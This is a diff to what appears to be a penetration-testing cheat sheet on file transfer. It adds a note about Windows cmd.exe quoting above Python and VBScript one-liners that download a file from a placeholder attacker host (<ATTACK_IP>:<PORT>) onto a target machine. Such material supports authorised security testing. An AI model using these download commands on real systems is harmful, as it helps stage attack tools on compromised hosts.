@@ -58,6 +58,8 @@ cscript.exe /nologo wget.vbs http://<ATTACK_IP>:<PORT>/<REMOTE_FILE> <LOCAL_FILE
 ## 3. Python 3 (Cross-Platform Download & Upload)
 **How to Use:** If Python 3 is installed on the target Windows machine, you can download or upload files using the exact same one-liners as Linux.
 
+> **Note:** In Windows `cmd.exe`, using double quotes (`"`) on the outside and single quotes (`'`) on the inside prevents syntax errors. The commands below are formatted specifically for Windows `cmd.exe`.
+
 **Download File (Kali to Target Windows):**
 ~~~cmd
 python3 -c "import urllib.request;urllib.request.urlretrieve('http://<ATTACK_IP>:<PORT>/<REMOTE_FILE>', '<LOCAL_FILE>')"
